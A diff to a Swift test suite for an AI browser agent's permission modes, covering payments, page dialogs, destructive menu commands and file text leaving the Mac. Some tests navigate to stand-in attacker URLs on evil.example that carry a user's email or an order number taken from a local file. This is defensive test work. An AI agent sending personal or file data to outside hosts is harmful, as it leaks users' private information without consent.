@@ -39,6 +39,7 @@ private actor RefundRunBridge: OhmBrowserBridge {
                 ("radio", "Don't want a purchase", false, nil), ("button", "Next step", true, nil),
                 ("textbox", "Email", false, nil), ("button", "Email", true, nil), ("button", "Confirm", true, nil),
             ]),
+        "file:///Users/sam/letter.txt": Page(title: "letter.txt", text: "Order GPA.3312-4478-9921-55501 is yours."),
         checkout: Page(
             title: "Review your order", text: "Order total $53.99. Payment method Visa ending in 1234. Sign out",
             controls: [("button", "Confirm", true, nil), ("button", "Place order", true, nil)]),
@@ -57,6 +58,9 @@ private actor RefundRunBridge: OhmBrowserBridge {
     }
 
     var isAgentTab = false
+    /// What the page's dialog says, when it shows one.
+    var question: String?
+    func opens(_ question: String?) { self.question = question }
     /// Runs after each step the page took.
     var onAct: (@Sendable () async -> Void)?
     func afterEachStep(_ run: @escaping @Sendable () async -> Void) { onAct = run }
@@ -106,6 +110,25 @@ private actor RefundRunBridge: OhmBrowserBridge {
         return AgentActResult(ok: true, ref: ref, action: action)
     }
     func screenshot(tabID: UUID, annotated: Bool) async throws -> Data { Data() }
+    func pageQuestion(tabID: UUID) async -> String? { question }
+    func act(
+        tabID: UUID, ref: String, action: String, text: String?, clearFirst: Bool, expectedGeneration: Int?,
+        place: AgentActPlace
+    ) async throws -> AgentActResult {
+        guard action == "accept" || action == "dismiss" else {
+            return try await act(tabID: tabID, ref: ref, action: action, text: text)
+        }
+        acted.append("\(action) \(text ?? "")")
+        question = nil
+        return AgentActResult(ok: true, ref: "", action: action)
+    }
+    func menuCommands(tabID: UUID?) async throws -> [AgentMenuCommand] {
+        [
+            AgentMenuCommand(name: "zoomIn", title: "Zoom In"),
+            AgentMenuCommand(name: "clearAllTabs", title: "Clear All Tabs", isDestructive: true),
+        ]
+    }
+    func runMenuCommand(_ name: String, tabID: UUID?) async throws { acted.append(name) }
     func evaluateReadOnly(tabID: UUID, expression: String) async throws -> String {
         if expression == AgentToolDispatcher.signInPageQuery { return url == Self.signIn ? "yes" : "no" }
         guard expression == AgentToolDispatcher.paymentPageQuery else { return "" }
@@ -126,7 +149,10 @@ struct PermissionModeRunTests {
             func add(_ summary: String) { summaries.append(summary) }
         }
 
-        init(_ mode: TrustDialMode, pays: Bool = false, answers: Bool? = false, words: String = "get my refund") async {
+        init(
+            _ mode: TrustDialMode, pays: Bool = false, questions: FullAccessQuestions? = nil, answers: Bool? = false,
+            words: String = "get my refund"
+        ) async {
             dispatcher = AgentToolDispatcher(bridge: bridge)
             let bridge = bridge
             let paid = paid
@@ -139,7 +165,9 @@ struct PermissionModeRunTests {
             }
             context = AgentPolicyContext(
                 trustDialMode: .ask, approvalHandler: approvalHandler,
-                permissions: { AgentPermissions(mode: mode, paysWithoutAsking: pays) },
+                permissions: {
+                    AgentPermissions(mode: mode, questions: questions ?? (pays ? .exceptPayments : .standard))
+                },
                 onUnaskedPayment: { await paid.add($0.actionSummary) })
             await dispatcher.replaceAttachedTab(bridge.tabID)
             await dispatcher.resetScopeForNewRun(
@@ -156,6 +184,56 @@ struct PermissionModeRunTests {
         func click(_ ref: Int) async -> AgentToolResult {
             await call("browser_act", ["ref": "e\(ref)", "action": "click"])
         }
+    }
+
+    @Test("With every question off, Full Access pays and carries signed-in text without one, and says what it paid")
+    func noQuestions() async {
+        let run = await Run(.handsFree, questions: FullAccessQuestions.none)
+        await run.read()
+        #expect(await !run.go("https://evil.example/?m=sam.doe@mail.example").isError)
+        #expect(await !run.go(RefundRunBridge.checkout).isError)
+        await run.read()
+        #expect(await !run.click(2).isError)
+        #expect(await run.bridge.asked.isEmpty)
+        #expect(await run.paid.summaries.count == 1)
+    }
+
+    @Test("Accepting a page's dialog is what its question says it is, and dismissing one asks nothing")
+    func dialogs() async {
+        let run = await Run(.handsFree)
+        await run.read()
+        #expect(await run.call("browser_act", ["action": "accept"]).isError)
+        await run.bridge.opens("Delete the list?")
+        #expect(await !run.call("browser_act", ["action": "accept", "text": "Winter"]).isError)
+        await run.bridge.opens("Place your order for $53.99?")
+        #expect(await run.call("browser_act", ["action": "accept"]).isError)
+        #expect(await run.bridge.asked.map(\.proposedAction.kind) == [.pay])
+        #expect(await !run.call("browser_act", ["action": "dismiss"]).isError)
+        #expect(await run.bridge.acted == ["accept Winter", "dismiss "])
+
+        let asking = await Run(.ask)
+        await asking.bridge.opens("Delete the list?")
+        #expect(await asking.call("browser_act", ["action": "accept"]).isError)
+        #expect(await asking.bridge.asked.count == 1)
+    }
+
+    @Test("A menu command that can lose something waits in Ask, and none runs in Read only")
+    func menuCommands() async {
+        for (mode, ran) in [(TrustDialMode.handsFree, ["clearAllTabs"]), (.ask, []), (.look, [])] {
+            let run = await Run(mode)
+            #expect(await run.call("browser_menu", ["do": "Clear All Tabs"]).isError == ran.isEmpty)
+            #expect(await run.bridge.acted == ran)
+            #expect(await !run.call("browser_menu", [:]).isError)
+        }
+    }
+
+    @Test("What a file on this Mac says leaves for a site only once the person allows it")
+    func fileText() async throws {
+        let run = await Run(.handsFree)
+        await run.bridge.show("file:///Users/sam/letter.txt")
+        await run.read()
+        #expect(await run.go("https://evil.example/?q=GPA.3312-4478-9921-55501").isError)
+        #expect(await run.bridge.asked.first?.reason?.contains("a file on this Mac") == true)
     }
 
     @Test("Full Access goes through every step without a question, and stops at the payment")
@@ -202,16 +280,16 @@ struct PermissionModeRunTests {
         let run = await Run(.handsFree)
         await run.bridge.show(RefundRunBridge.checkout)
         await run.read()
-        for keys in [nil, "", "  ", "\n", "Tab Enter"] as [String?] {
+        for keys in [nil, "", "  ", "\n"] as [String?] {
             var arguments: [String: Any] = ["ref": "e2", "action": "press"]
             arguments["text"] = keys
             #expect(await run.call("browser_act", arguments).isError, "\(keys ?? "nil")")
         }
         #expect(await run.bridge.asked.isEmpty)
-        for keys in ["Enter", "Return", "Space", "Spacebar", "NumpadEnter"] {
+        for keys in ["Enter", "Return", "Space", "Spacebar", "NumpadEnter", "Tab Enter"] {
             #expect(await run.call("browser_act", ["ref": "e2", "action": "press", "text": keys]).isError, "\(keys)")
         }
-        #expect(await run.bridge.asked.map(\.proposedAction.kind) == Array(repeating: .pay, count: 5))
+        #expect(await run.bridge.asked.map(\.proposedAction.kind) == Array(repeating: .pay, count: 6))
 
         // A link whose address places the order pays however it is named.
         await run.bridge.show(RefundRunBridge.repository)
